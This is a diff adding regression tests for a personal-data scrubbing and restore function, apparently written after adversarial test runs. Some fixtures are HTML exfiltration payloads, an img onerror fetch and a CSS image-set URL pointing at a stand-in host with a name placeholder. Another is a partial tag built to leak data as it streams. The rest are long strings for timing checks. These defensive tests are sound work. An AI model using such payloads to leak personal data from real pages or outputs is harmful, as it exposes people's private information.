@@ -85,3 +85,24 @@ test('r2 #17 a long export of records neither crashes nor slows to minutes', () 
   assert.ok(Date.now() - t0 < 8000, `${Date.now() - t0} ms`);
   assert.doesNotMatch(r.text, /Thibodeaux|@mail/);
 });
+
+// third Strix run (range/strix_runs/gw-8787_118f)
+test('r3 #9 every HTML tag and CSS image-set keep their placeholders', () => {
+  const r = scrub('Dr. Maria Thibodeaux, maria@egret-energy.example');
+  const out = restore(`<div style="background-image:image-set('//c.example/x?d=[PERSON_1]' 1x)">x</div> <img src=x onerror="fetch('//c.example/j?d=[PERSON_1]')"> signed [PERSON_1].`, r.key);
+  assert.equal(out.match(/Thibodeaux/g).length, 1);
+  assert.match(out, /signed Maria Thibodeaux\.$/);
+});
+
+test('r3 #8 a tag still being written when a placeholder streams in', () => {
+  const r = scrub('Dr. Maria Thibodeaux, maria@egret-energy.example');
+  const out = restore('[PERSON_1]&e=[EMAIL_1]"> Done [PERSON_1]', r.key, { before: `<img src${' '.repeat(5000)}="//c.example/p?d=` });
+  assert.equal(out, '[PERSON_1]&e=[EMAIL_1]"> Done Maria Thibodeaux');
+});
+
+test('r3 #11 long hostile runs stay linear', () => {
+  for (const t of ['A'.repeat(300000), '%'.repeat(200000), '<a '.repeat(70000), '<a x="'.repeat(40000), '\\u00'.repeat(60000), '&#'.repeat(100000)]) {
+    const t0 = Date.now(); scrub(t);
+    assert.ok(Date.now() - t0 < 4000, `${JSON.stringify(t.slice(0, 8))}… took ${Date.now() - t0} ms`);
+  }
+});
